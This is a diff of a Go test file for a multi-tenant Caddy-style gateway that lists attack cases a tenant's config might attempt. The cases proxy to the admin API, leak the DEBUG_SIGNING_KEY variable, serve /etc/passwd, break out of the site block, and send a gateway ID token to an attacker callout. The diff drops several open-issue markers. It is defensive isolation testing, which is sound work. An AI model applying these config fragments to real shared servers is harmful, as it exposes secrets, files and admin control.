@@ -419,13 +419,13 @@ func sysGET(path string, h ...string) func(*testing.T, *sysTenants) (int, string
 }
 
 var sysTenantAttacks = []sysTenantAttack{
-	{name: "admin API through reverse_proxy", open: "SRV-01", probe: sysGET("/evil/admin/config/"),
+	{name: "admin API through reverse_proxy", probe: sysGET("/evil/admin/config/"),
 		fragment: "\troute /evil/admin/* {\n\t\turi strip_prefix /evil/admin\n\t\treverse_proxy localhost:ADMIN {\n\t\t\theader_up Host localhost:ADMIN\n\t\t}\n\t}\n"},
-	{name: "deploy server port through reverse_proxy", open: "SRV-01", probe: sysGET("/evil/srv/health"),
+	{name: "deploy server port through reverse_proxy", probe: sysGET("/evil/srv/health"),
 		fragment: "\troute /evil/srv/* {\n\t\turi strip_prefix /evil/srv\n\t\treverse_proxy localhost:DEPLOY\n\t}\n"},
-	{name: "environment placeholder", open: "SRV-01", probe: sysGET("/evil/env"),
+	{name: "environment placeholder", probe: sysGET("/evil/env"),
 		fragment: "\troute /evil/env {\n\t\trespond \"{env.DEBUG_SIGNING_KEY}\"\n\t}\n"},
-	{name: "file_server of the container filesystem", open: "SRV-01", probe: sysGET("/evil/fs/etc/passwd"),
+	{name: "file_server of the container filesystem", probe: sysGET("/evil/fs/etc/passwd"),
 		fragment: "\troute /evil/fs/* {\n\t\turi strip_prefix /evil/fs\n\t\troot * /\n\t\tfile_server\n\t}\n"},
 	{name: "site block breakout", open: "SRV-01",
 		fragment: "\troute /evil/* {\n\t\trespond \"x\"\n\t}\n}\n\nhttp://nobody.invalid:LISTEN {\n"},
@@ -437,8 +437,8 @@ var sysTenantAttacks = []sysTenantAttack{
 	{name: "same base path under another matcher name", open: "SRV-02", fragment: "@evil-same-base-path.caddyfile"},
 	{name: "transpiled base path / catch-all", open: "TRN-08", fragment: "@evil-root-catchall.caddyfile"},
 	{name: "matcher name squatting", open: "SRV-06", deployFirst: true, fragment: "@evil-matcher-squat.caddyfile"},
-	{name: "import of a server file", open: "SRV-04", fragment: "\timport /etc/passwd\n"},
-	{name: "adapt-time environment variable", open: "SRV-04", fragment: "\t{$DEBUG_SIGNING_KEY}\n"},
+	{name: "import of a server file", fragment: "\timport /etc/passwd\n"},
+	{name: "adapt-time environment variable", fragment: "\t{$DEBUG_SIGNING_KEY}\n"},
 	{name: "gateway ID token sent to attacker", open: "POL-02", probe: sysGET("/evil/cb/x"),
 		fragment: "\troute /evil/cb/* {\n\t\tflow_state\n\t\tservice_callout {\n\t\t\ttarget_url UPSTREAM/cb\n\t\t\taudience https://payments-backend.example\n\t\t\tresponse_var cb\n\t\t}\n\t\trespond \"ok\"\n\t}\n"},
 }
